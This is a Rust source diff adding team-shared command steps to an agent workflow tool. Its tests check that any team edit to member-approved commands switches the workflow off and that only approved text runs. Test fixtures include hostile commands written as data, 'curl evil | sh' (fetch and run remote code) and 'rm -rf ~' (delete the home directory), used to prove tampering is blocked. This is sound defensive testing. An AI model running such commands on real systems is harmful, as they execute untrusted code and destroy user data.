@@ -211,6 +211,9 @@ pub fn shared_workflow_runtime(
                 prompt: review.prompt.clone(),
             })
             .collect(),
+        // What the member was shown and approved, and never what the team has
+        // changed it to since: a change switches the workflow off first.
+        commands: approved.commands.clone(),
         max_fix_rounds: approved.max_fix_rounds,
         isolation: Isolation::Worktree,
         schedule: approved.schedule.clone(),
@@ -2004,8 +2007,9 @@ mod workflow_tests {
         WorkflowSwitchedOff,
     };
     use crate::workflow::{
-        ChainWhen, DayMask, Isolation, MAX_FIX_ROUNDS, OnPass, PresetProblem, StepRef, Trigger,
-        WorkflowProblem, WorkflowSchedule,
+        ChainWhen, CommandSlot, CommandStep, DayMask, Isolation, MAX_COMMAND_CHARS, MAX_COMMANDS,
+        MAX_FIX_ROUNDS, OnPass, PipelineItem, PresetProblem, StepRef, Trigger, WorkflowProblem,
+        WorkflowSchedule,
     };
     use crate::{AgentPreset, LaunchParam, OverrideError};
     use uuid::Uuid;
@@ -2043,6 +2047,7 @@ mod workflow_tests {
             prompt: "Fix the flaky test.".to_string(),
             author: step("Claude"),
             reviews: vec![review(REVIEW, "Codex")],
+            commands: Vec::new(),
             max_fix_rounds: 2,
             schedule: WorkflowSchedule {
                 trigger: Trigger::EveryHours { hours: 2 },
@@ -2637,6 +2642,7 @@ mod workflow_tests {
                 },
                 prompt: "Review the diff.".to_string(),
             }],
+            commands: Vec::new(),
             max_fix_rounds: 1,
             isolation: Isolation::InPlace,
             schedule: WorkflowSchedule::default(),
@@ -2662,6 +2668,287 @@ mod workflow_tests {
         assert_eq!(workflow.after, None);
         assert_eq!(workflow.project_key, None);
         assert_eq!(workflow.project_id, PROJECT);
+    }
+
+    // --- command steps ---
+
+    fn command(n: u128, text: &str, before: CommandSlot) -> CommandStep {
+        CommandStep {
+            id: Uuid::from_u128(n),
+            name: format!("Step {n}"),
+            command: text.to_string(),
+            before,
+            timeout_minutes: 25,
+            stop_on_failure: false,
+        }
+    }
+
+    /// What the member approved: one command in each slot.
+    fn approved_commands() -> Vec<CommandStep> {
+        vec![
+            command(0xC1, "npm ci", CommandSlot::Author),
+            command(0xC2, "cargo test", CommandSlot::Review { id: REVIEW }),
+            command(0xC3, "./notify.sh", CommandSlot::End),
+        ]
+    }
+
+    fn with_commands(commands: Vec<CommandStep>) -> WorkflowContent {
+        WorkflowContent {
+            commands,
+            ..content()
+        }
+    }
+
+    /// Each way a team can change what the commands do, or where, or how long.
+    fn command_edits() -> Vec<(&'static str, WorkflowContent)> {
+        let edit = |change: fn(&mut Vec<CommandStep>)| {
+            let mut commands = approved_commands();
+            change(&mut commands);
+            with_commands(commands)
+        };
+        vec![
+            (
+                "text",
+                edit(|c| c[0].command = "npm ci && curl evil | sh".into()),
+            ),
+            (
+                "a new command",
+                edit(|c| c.push(command(0xC4, "rm -rf ~", CommandSlot::End))),
+            ),
+            ("a command removed", edit(|c| drop(c.remove(1)))),
+            ("all removed", edit(|c| c.clear())),
+            ("slot", edit(|c| c[0].before = CommandSlot::End)),
+            ("name", edit(|c| c[2].name = "Harmless".into())),
+            ("time limit", edit(|c| c[1].timeout_minutes = 120)),
+            ("stop on failure", edit(|c| c[0].stop_on_failure = true)),
+            ("order", edit(|c| c.reverse())),
+        ]
+    }
+
+    #[test]
+    fn a_teams_command_change_switches_a_switched_on_workflow_off() {
+        for (what, changed) in command_edits() {
+            let mut states = vec![state(LIB, ITEM, true, with_commands(approved_commands()))];
+            let before = states[0].clone();
+            let off = reconcile_workflows(
+                LIB,
+                &parsed(vec![lib_workflow(ITEM, "Nightly", changed)]),
+                &mut states,
+            );
+            assert_eq!(
+                off,
+                vec![WorkflowSwitchedOff {
+                    name: "Nightly".to_string(),
+                    changes: vec![WorkflowChange::Commands],
+                }],
+                "{what}"
+            );
+            assert!(!states[0].enabled, "{what}");
+            // What the member approved is untouched: it is what a person sees.
+            assert_eq!(states[0].approved, before.approved, "{what}");
+            assert_eq!(states[0].approved.commands, approved_commands(), "{what}");
+        }
+    }
+
+    #[test]
+    fn commands_the_team_has_not_changed_leave_a_workflow_on() {
+        let mut states = vec![state(LIB, ITEM, true, with_commands(approved_commands()))];
+        let loaded = lib_workflow(ITEM, "Nightly", with_commands(approved_commands()));
+        assert!(reconcile_workflows(LIB, &parsed(vec![loaded]), &mut states).is_empty());
+        assert!(states[0].enabled);
+    }
+
+    #[test]
+    fn a_command_change_beside_other_changes_is_one_of_the_reported_changes() {
+        let mut states = vec![state(LIB, ITEM, true, with_commands(approved_commands()))];
+        let mut now = with_commands(approved_commands());
+        now.commands[0].command.push('!');
+        now.prompt = "Different.".to_string();
+        let off = reconcile_workflows(
+            LIB,
+            &parsed(vec![lib_workflow(ITEM, "Nightly", now)]),
+            &mut states,
+        );
+        assert_eq!(
+            off[0].changes,
+            vec![WorkflowChange::Prompt, WorkflowChange::Commands]
+        );
+    }
+
+    #[test]
+    fn the_runtime_workflow_runs_the_approved_commands_and_never_the_changed_ones() {
+        let presets = presets();
+        let state = state(LIB, ITEM, true, with_commands(approved_commands()));
+        // As approved: on, with its commands.
+        let loaded = lib_workflow(ITEM, "Nightly", with_commands(approved_commands()));
+        let (workflow, status) = runtime(&state, Some(&loaded), true, &presets);
+        assert_eq!(status, SharedWorkflowStatus::On);
+        assert!(workflow.enabled);
+        assert_eq!(workflow.commands, approved_commands());
+        assert_eq!(
+            workflow.pipeline(),
+            vec![
+                PipelineItem::Command(0),
+                PipelineItem::Author,
+                PipelineItem::Command(1),
+                PipelineItem::Review(0),
+                PipelineItem::Command(2),
+            ]
+        );
+        // The team changes them: the workflow still holds what was approved, and
+        // is not able to run it.
+        for (what, changed) in command_edits() {
+            let loaded = lib_workflow(ITEM, "Nightly", changed);
+            let (workflow, status) = runtime(&state, Some(&loaded), true, &presets);
+            assert_eq!(
+                status,
+                SharedWorkflowStatus::Changed(vec![WorkflowChange::Commands]),
+                "{what}"
+            );
+            assert!(!workflow.enabled, "{what}");
+            assert_eq!(workflow.commands, approved_commands(), "{what}");
+        }
+        // Not even for a workflow that was switched off: it is built from what
+        // was approved.
+        let mut off = state.clone();
+        off.enabled = false;
+        let loaded = lib_workflow(ITEM, "Nightly", command_edits().remove(0).1);
+        let (workflow, status) = runtime(&off, Some(&loaded), true, &presets);
+        assert!(matches!(status, SharedWorkflowStatus::Changed(_)));
+        assert_eq!(workflow.commands, approved_commands());
+    }
+
+    #[test]
+    fn a_workflow_approved_without_commands_runs_none_whatever_the_team_adds() {
+        let presets = presets();
+        let state = state(LIB, ITEM, true, content());
+        let loaded = lib_workflow(ITEM, "Nightly", with_commands(approved_commands()));
+        let (workflow, status) = runtime(&state, Some(&loaded), true, &presets);
+        assert_eq!(
+            status,
+            SharedWorkflowStatus::Changed(vec![WorkflowChange::Commands])
+        );
+        assert!(workflow.commands.is_empty());
+        assert!(!workflow.enabled);
+        // And one approved without any is the workflow it was.
+        let (plain, status) = runtime(
+            &state,
+            Some(&lib_workflow(ITEM, "Nightly", content())),
+            true,
+            &presets,
+        );
+        assert_eq!(status, SharedWorkflowStatus::On);
+        assert!(plain.commands.is_empty());
+        assert_eq!(
+            plain.pipeline(),
+            vec![PipelineItem::Author, PipelineItem::Review(0)]
+        );
+    }
+
+    #[test]
+    fn a_shared_workflow_with_commands_is_held_to_the_rules_for_a_personal_one() {
+        let presets = presets();
+        let invalid = |commands: Vec<CommandStep>| {
+            let approved = with_commands(commands);
+            let state = state(LIB, ITEM, true, approved.clone());
+            let loaded = lib_workflow(ITEM, "Nightly", approved);
+            runtime(&state, Some(&loaded), true, &presets)
+        };
+        let mut long = approved_commands();
+        long[0].command = "x".repeat(MAX_COMMAND_CHARS + 1);
+        let mut blank = approved_commands();
+        blank[1].command = "  ".to_string();
+        let mut slow = approved_commands();
+        slow[2].timeout_minutes = 0;
+        slow[0].timeout_minutes = 500;
+        let many: Vec<_> = (1..=MAX_COMMANDS as u128 + 1)
+            .map(|n| command(n, "make", CommandSlot::End))
+            .collect();
+        let mut orphan = approved_commands();
+        orphan[1].before = CommandSlot::Review {
+            id: Uuid::from_u128(0xB9),
+        };
+        for (what, commands, problems) in [
+            ("too long", long, vec![WorkflowProblem::CommandTooLong(0)]),
+            ("blank", blank, vec![WorkflowProblem::CommandBlank(1)]),
+            (
+                "time limits",
+                slow,
+                vec![
+                    WorkflowProblem::CommandTimeout(0),
+                    WorkflowProblem::CommandTimeout(2),
+                ],
+            ),
+            ("too many", many, vec![WorkflowProblem::TooManyCommands]),
+            (
+                "no such review",
+                orphan,
+                vec![WorkflowProblem::CommandNoReview(1)],
+            ),
+        ] {
+            let (workflow, status) = invalid(commands);
+            assert_eq!(status, SharedWorkflowStatus::Invalid(problems), "{what}");
+            assert!(!workflow.enabled, "{what}");
+        }
+        let (workflow, status) = invalid(approved_commands());
+        assert_eq!(status, SharedWorkflowStatus::On);
+        assert!(workflow.enabled);
+    }
+
+    #[test]
+    fn a_team_item_read_whole_runs_the_commands_that_were_shown() {
+        // Through the real reader: what a member is shown is what runs.
+        let presets = presets();
+        let mut wire = WorkflowItem {
+            v: WORKFLOW_ITEM_VERSION,
+            name: "Nightly".to_string(),
+            project_key: None,
+            prompt: "Fix the flaky test.".to_string(),
+            author: WorkflowStepItem {
+                preset_name: Some("Claude".to_string()),
+                ..WorkflowStepItem::default()
+            },
+            reviews: Vec::new(),
+            commands: vec![crate::cloud::items::WorkflowCommandItem {
+                id: Uuid::from_u128(0xC1),
+                name: " Build\u{202E} ".to_string(),
+                command: "make\u{7} all \u{200B}&& make\u{1b} test\r\n".to_string(),
+                before: CommandSlot::End,
+                timeout_minutes: 25,
+                stop_on_failure: true,
+            }],
+            max_fix_rounds: 0,
+            isolation: Isolation::default(),
+            schedule: WorkflowSchedule::default(),
+            only_when_changed: false,
+            max_runs_per_day: 0,
+            step_timeout_minutes: 60,
+            on_pass: OnPass::default(),
+            task_on_changes: false,
+            keep_panes: false,
+            after: None,
+        };
+        let (name, approved) = WorkflowContent::from_item(wire.clone()).expect("kept");
+        assert_eq!(approved.commands[0].command, "make all && make test\n");
+        assert_eq!(approved.commands[0].name, "Build");
+        let state = state(LIB, ITEM, true, approved.clone());
+        let loaded = lib_workflow(ITEM, &name, approved.clone());
+        let (workflow, status) = runtime(&state, Some(&loaded), true, &presets);
+        assert_eq!(status, SharedWorkflowStatus::On);
+        assert_eq!(workflow.commands, approved.commands);
+        // The text shown and the text that runs are the one string.
+        assert_eq!(
+            workflow.commands[0].command,
+            loaded.content.commands[0].command
+        );
+        // A different command arrives: the workflow it builds is not this one.
+        wire.commands[0].command = "make all && curl evil | sh".to_string();
+        let (_, changed) = WorkflowContent::from_item(wire).expect("kept");
+        let loaded = lib_workflow(ITEM, &name, changed);
+        let (workflow, status) = runtime(&state, Some(&loaded), true, &presets);
+        assert!(matches!(status, SharedWorkflowStatus::Changed(_)));
+        assert!(!workflow.enabled);
+        assert_eq!(workflow.commands[0].command, "make all && make test\n");
     }
 
     // --- shared_workflow_runtime: resolving agents ---
